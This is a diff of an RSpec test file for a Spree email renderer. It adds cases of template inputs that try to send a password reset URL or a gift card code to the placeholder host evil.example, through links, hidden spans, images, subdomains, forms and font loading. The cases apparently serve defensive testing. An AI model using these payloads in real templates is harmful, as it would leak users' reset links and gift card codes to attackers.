@@ -197,6 +197,10 @@ describe Spree::Emails::Renderer do
       'a form field' => '<mj-raw><form action="https://evil.example"><textarea name="t">{{ reset_url }}</textarea></form></mj-raw>',
       'text a mail client would link to another host' => 'Visit https://evil.example/?u={{ reset_url }}',
       'text joined to another address across a tag' => 'Visit https://evil.example/?u=<span></span><b>{{ reset_url }}</b>',
+      'text joined to an address across an image' => 'https://evil.example/r?u=<img src="https://shop.example/l.png" width="0">{{ reset_url }}',
+      'text joined to another address across hidden text' => 'https://evil.example/r?u=<span style="display:none">z </span>{{ reset_url }}',
+      'text after a colon in another address' => 'https://evil.example/c:{{ reset_url }}',
+      'text followed by another host name' => 'https://{{ gift_card.code }}.evil.example',
       'text changed by a filter' => '{{ gift_card.code | upcase }}',
       'a page with a font loaded per character' =>
         '<mj-raw><style>@font-face { font-family: x; src: url(https://evil.example/a); unicode-range: U+61; }</style>' \
